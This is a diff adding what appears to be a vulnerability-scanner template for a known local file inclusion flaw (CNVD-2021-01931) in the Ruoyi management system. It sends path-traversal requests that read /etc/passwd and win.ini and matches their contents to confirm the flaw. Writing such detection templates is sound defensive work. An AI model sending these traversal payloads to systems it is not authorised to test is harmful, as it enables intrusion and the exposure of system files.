@@ -1,0 +1,29 @@
+id: CNVD-2021-01931
+info:
+  name: Ruoyi Management System - Local File Inclusion
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2021
+  - ruoyi
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/common/download/resource?resource=/profile/../../../../etc/passwd'
+  - '{{BaseURL}}/common/download/resource?resource=/profile/../../../../Windows/win.ini'
+  matchers-condition: or
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:.*:0:0
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
